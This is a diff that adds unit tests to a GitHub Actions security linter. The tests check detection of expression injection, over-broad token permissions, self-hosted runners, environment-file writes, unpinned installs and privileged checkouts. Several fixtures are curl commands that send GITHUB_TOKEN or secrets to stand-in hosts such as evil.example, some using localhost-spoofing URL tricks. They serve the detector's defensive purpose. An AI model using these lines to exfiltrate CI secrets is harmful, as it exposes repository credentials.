@@ -1,4 +1,5 @@
 """GitHub Actions rules added in 0.12."""
+import time
 import unittest
 
 from agentic_code_review.rules.base import run_rules
@@ -47,6 +48,145 @@ class RunMappingsAreNotScripts(unittest.TestCase):
             src = ("on: issues\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n"
                    f"      - {head}\n          echo ${{{{ github.event.issue.title }}}}\n")
             self.assertEqual([line for line, *_ in found(src, "ACR-GHA-002")], [7], head)
+
+
+class ExpressionsThatPrintUntrustedText(unittest.TestCase):
+    """What counts is what ${{ }} prints: the text itself, however it is reached, not a true or false about it."""
+
+    def found(self, expression):
+        src = f"on: issues\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo ${{{{ {expression} }}}}\n"
+        return found(src, "ACR-GHA-002")
+
+    def test_the_text_inside_a_function_or_after_a_condition(self):
+        for expression in ("toJSON(github.event.issue.title)", "format('{0}!', github.event.comment.body)",
+                           "join(github.event.pull_request.labels.*.name, ',')", "github.head_ref || github.ref_name",
+                           "github.event_name == 'pull_request' && github.head_ref || github.ref_name",
+                           "(startsWith(github.ref, 'refs/') && github.head_ref) || 'main'"):
+            self.assertEqual(len(self.found(expression)), 1, expression)
+
+    def test_a_comparison_or_a_check_prints_true_or_false(self):
+        for expression in ("github.event.issue.title == 'x'", "'x' != github.event.issue.title", "github.head_ref == github.ref_name",
+                           "contains(github.event.issue.title, 'x')", "startsWith(toJSON(github.event.comment.body), '/run')",
+                           "github.head_ref == 'main' && 'prod' || 'dev'", "github.head_ref && 'pr' || 'push'", "!github.head_ref",
+                           "github.event.pull_request.base.ref", "'github.event.issue.title'"):
+            self.assertEqual(self.found(expression), [], expression)
+
+    def test_an_expression_thousands_of_characters_long(self):
+        start = time.perf_counter()
+        self.assertEqual(len(self.found("(" * 9000 + "github.head_ref" + ")" * 9000)), 1)
+        self.found("github." + "a." * 9000)
+        self.assertLess(time.perf_counter() - start, 1)
+
+
+class WhereAScriptEnds(unittest.TestCase):
+    TITLE = "${{ github.event.issue.title }}"
+
+    def lines(self, steps):
+        return [line for line, *_ in found("on: issues\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n" + steps, "ACR-GHA-002")]
+
+    def test_env_after_the_script_of_a_widely_indented_step_is_not_the_script(self):
+        step = ("      -   run: |\n            echo \"$TITLE\"\n          env:\n            TITLE: {0}\n"
+                "      -   run: |\n            echo {0}\n").format(self.TITLE)
+        self.assertEqual(self.lines(step), [11])
+
+    def test_a_script_that_writes_a_file_with_run_in_it_goes_on_to_its_own_end(self):
+        step = ("      - run: |\n          cat > w.yml <<EOF\n          steps:\n            - run: echo hi\n          EOF\n"
+                "          echo {0}\n        env:\n          TITLE: {0}\n").format(self.TITLE)
+        self.assertEqual(self.lines(step), [11])
+
+    def test_a_script_begun_on_the_line_of_run_goes_on_below_it(self):
+        for first in ("echo hi &&", "\"echo hi;"):
+            step = f"      - run: {first}\n          echo {self.TITLE}\n        env:\n          TITLE: {self.TITLE}\n"
+            self.assertEqual(self.lines(step), [7], first)
+
+
+class PermissionForms(unittest.TestCase):
+    """permissions: written on one line or with its values in quotes, for ACR-GHA-004 and ACR-GHA-007."""
+
+    def found(self, permissions, rule_id):
+        return [(line, severity) for line, severity, _ in found(
+            f"on: push\n{permissions}\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n      - run: make\n", rule_id)]
+
+    def test_write_all_in_quotes(self):
+        for value in ("write-all", '"write-all"', "'write-all'  # for now"):
+            self.assertEqual(self.found(f"permissions: {value}", "ACR-GHA-004"), [(2, "MEDIUM")], value)
+            self.assertEqual(self.found(f"permissions: {value}", "ACR-GHA-007"), [], value)
+
+    def test_the_oidc_token_on_the_line_of_permissions_or_in_quotes(self):
+        for permissions, line in (("permissions: {id-token: write}", 2), ("permissions: { contents: read, 'id-token': \"write\" }", 2),
+                                  ("permissions:\n  id-token: 'write'", 3), ("permissions: {\n  id-token: write }", 3),
+                                  ("permissions:\n# for the deploy\n  id-token: write", 4)):
+            self.assertEqual(self.found(permissions, "ACR-GHA-007"), [(line, "MEDIUM")], permissions)
+            self.assertEqual(self.found(permissions, "ACR-GHA-004"), [], permissions)
+
+    def test_a_token_not_granted_is_quiet(self):
+        for permissions in ("permissions: {contents: read, id-token: none}", "permissions: {contents: read}  # no id-token: write here",
+                            "permissions: read-all  # was write-all", "permissions:\n  contents: read  # id-token: write is the deploy job's"):
+            self.assertEqual(self.found(permissions, "ACR-GHA-007") + self.found(permissions, "ACR-GHA-004"), [], permissions)
+
+
+class SelfHostedRunnerForms(unittest.TestCase):
+    def lines(self, runs_on):
+        return [line for line, *_ in found("on: pull_request\npermissions: {}\njobs:\n  a:\n    runs-on:" + runs_on
+                                           + "\n    steps:\n      - run: echo self-hosted\n", "ACR-GHA-009")]
+
+    def test_each_way_of_naming_the_labels(self):
+        for runs_on, line in ((" self-hosted", 5), (" [self-hosted, gpu]", 5), (" {group: x, labels: [self-hosted]}", 5),
+                              ("\n      group: x\n      labels: [self-hosted, linux]", 7), ("\n      labels: self-hosted", 6),
+                              ("\n      labels:\n        - linux\n        - self-hosted", 8), (" [\n      self-hosted, linux]", 6),
+                              ("\n      # the GPU machine\n      - self-hosted", 7), ("\n    - 'self-hosted'", 6)):
+            self.assertEqual(self.lines(runs_on), [line], runs_on)
+
+    def test_a_comment_that_names_it_is_not_a_label(self):
+        for runs_on in (" ubuntu-latest # not self-hosted", "\n      # self-hosted was too slow\n      - ubuntu-latest",
+                        "\n      group: large\n    name: self-hosted tests"):
+            self.assertEqual(self.lines(runs_on), [], runs_on)
+
+
+class EnvironmentFileWrites(unittest.TestCase):
+    def lines(self, run):
+        src = ("on: pull_request_target\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n      - env:\n"
+               f"          TITLE: ${{{{ github.event.pull_request.title }}}}\n        run: {run}\n")
+        return [line for line, *_ in found(src, "ACR-GHA-015")]
+
+    def test_each_way_of_writing_the_file(self):
+        for run in ('echo "T=$TITLE" >> "$GITHUB_ENV"', 'echo "T=$TITLE" | tee -a "$GITHUB_ENV"', "echo T=$TITLE | tee --append $GITHUB_ENV",
+                    "echo $TITLE | tee $GITHUB_PATH", 'echo "T=$TITLE" >> ${{ github.env }}', 'echo "$TITLE" >> "${{ github.path }}"'):
+            self.assertEqual(self.lines(run), [8], run)
+
+    def test_reading_the_file_or_writing_another_is_quiet(self):
+        for run in ('echo "$TITLE" | tee -a "$GITHUB_STEP_SUMMARY"', 'cat "$GITHUB_ENV"; echo "$TITLE"', 'echo "$TITLE" >> title.txt',
+                    'echo "T=ok" | tee -a "$GITHUB_ENV"'):
+            self.assertEqual(self.lines(run), [], run)
+
+
+class MovingGitInstall(unittest.TestCase):
+    SHA = "60a0d83039c74a4aee543508d2ffcb1c3799cdea"
+
+    def lines(self, script):
+        body = "".join(f"          {line}\n" for line in script.split("\n"))
+        return [line for line, *_ in found("on: push\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n      - run: |\n" + body,
+                                           "ACR-GHA-016")]
+
+    def test_an_install_written_over_several_lines(self):
+        self.assertEqual(self.lines(f"pip install --no-cache-dir \\\n  git+https://github.com/o/a@{self.SHA} \\\n  git+https://github.com/o/r@main\npytest"), [9])
+        self.assertEqual(self.lines("cargo install \\\n  --git https://github.com/o/r \\\n  --locked"), [8])
+        self.assertEqual(self.lines(f"pip install \\\n  git+https://github.com/o/r@{self.SHA}\necho git+https://github.com/o/r"), [])
+
+    def test_cargos_rev_counts_wherever_it_is(self):
+        for script in (f"cargo install --rev {self.SHA} --git https://github.com/o/r", f"cargo install --git https://github.com/o/r --rev={self.SHA}",
+                       f"cargo install --git https://github.com/o/r \\\n  --rev {self.SHA} tool"):
+            self.assertEqual(self.lines(script), [], script)
+        for script in ("cargo install --git https://github.com/o/r --branch main", "cargo install --rev main --git https://github.com/o/r"):
+            self.assertEqual(self.lines(script), [7], script)
+
+
+class SecretsInheritedAboveUses(unittest.TestCase):
+    def test_the_called_workflow_may_be_named_after_the_secrets(self):
+        src = ("on: push\njobs:\n  local:\n    secrets: inherit\n    uses: ./.github/workflows/build.yml\n  release:\n    secrets: inherit\n"
+               "    # shared by every repository\n    with:\n      env: prod\n    uses: other-org/ci/.github/workflows/release.yml@v1\n")
+        self.assertEqual(found(src, "ACR-GHA-008"),
+                         [(7, "MEDIUM", "'other-org/ci/.github/workflows/release.yml@v1' receives every secret in this repository.")])
 
 
 class ActorBotCheck(unittest.TestCase):
@@ -197,6 +337,27 @@ class PrivilegedCheckoutForms(unittest.TestCase):
         self.assertEqual([line for line, *_ in found(self.wf(with_), "ACR-GHA-001")], [10])
 
 
+class PrivilegedCheckoutOnACondition(unittest.TestCase):
+    """ref: with the PR's code behind a condition or built by format() checks out the same code."""
+
+    def lines(self, ref):
+        return [line for line, *_ in found("on: [push, pull_request_target]\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n"
+                                           f"      - uses: actions/checkout@v4\n        with:\n          ref: {ref}\n", "ACR-GHA-001")]
+
+    def test_the_pull_requests_code_after_a_condition_or_from_format(self):
+        for ref in ("${{ github.event_name == 'pull_request_target' && github.event.pull_request.head.sha || github.sha }}",
+                    "${{ inputs.ref || github.event.pull_request.head.sha }}", "${{ github.event.pull_request.head.sha || github.sha }}",
+                    "${{ format('refs/pull/{0}/merge', github.event.pull_request.number) }}"):
+            self.assertEqual(self.lines(ref), [8], ref)
+
+    def test_another_ref_or_a_condition_that_leaves_forks_out_is_quiet(self):
+        for ref in ("${{ github.event.pull_request.head.sha != '' && github.event.pull_request.base.sha || github.sha }}",
+                    "${{ github.event_name == 'pull_request' && github.event.pull_request.head.sha || github.sha }}",
+                    "${{ github.event.pull_request.head.repo.full_name == github.repository && github.head_ref || github.ref }}",
+                    "${{ format('refs/heads/{0}', github.event.repository.default_branch) }}"):
+            self.assertEqual(self.lines(ref), [], ref)
+
+
 class WorkflowRunInjection(unittest.TestCase):
     def wf(self, expr):
         return ("on:\n  workflow_run:\n    workflows: [ci]\n    types: [completed]\njobs:\n  report:\n    runs-on: ubuntu-24.04\n"
@@ -311,6 +472,29 @@ class SecretSentOut(unittest.TestCase):
             self.assertEqual(self.details(f'curl -H "Authorization: Bearer $GITHUB_TOKEN" "{url}"'), [], url)
         self.assertEqual(len(self.details('curl -H "Authorization: Bearer $GITHUB_TOKEN" "$TARGET/repos"')), 1)
         self.assertEqual(len(self.details('curl -d "$GITHUB_TOKEN" https://x.example/?from=$GITHUB_API_URL')), 1)
+
+
+class SecretSentToThisMachine(unittest.TestCase):
+    def details(self, url):
+        return [detail for *_, detail in found("on: push\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n"
+                                               f"      - run: curl -H 'X-Key: ${{{{ secrets.KEY }}}}' {url}\n", "ACR-GHA-014")]
+
+    def test_a_service_the_job_itself_runs_is_not_an_external_host(self):
+        for url in ("http://localhost:8080/v1/models", "http://127.0.0.1:9000/", '"http://[::1]:3000/x"', "https://localhost"):
+            self.assertEqual(self.details(url), [], url)
+
+    def test_a_name_that_only_starts_like_it_or_a_second_host_is_reported(self):
+        for url in ("http://localhost.evil.example/x", "http://localhost@evil.example/x", "http://localhost:80@evil.example/x",
+                    "http://localhost:8080/x https://evil.example/x"):
+            self.assertEqual(len(self.details(url)), 1, url)
+            self.assertIn("evil.example", self.details(url)[0], url)
+
+    def test_the_job_token_as_the_password_in_a_github_url(self):
+        for url in ("https://x-access-token:${GITHUB_TOKEN}@github.com/o/r/archive/v1.tar.gz",
+                    "https://x:${{ secrets.PAT }}@raw.githubusercontent.com/o/r/main/f"):
+            self.assertEqual(self.details(url), [], url)
+        for url in ("https://x:${{ secrets.PAT }}@evil.example/f", "https://evil.example?@github.com/", "https://evil.example/@github.com/"):
+            self.assertEqual(len(self.details(url)), 1, url)
 
 
 class SecretSentOutOverSeveralLines(unittest.TestCase):
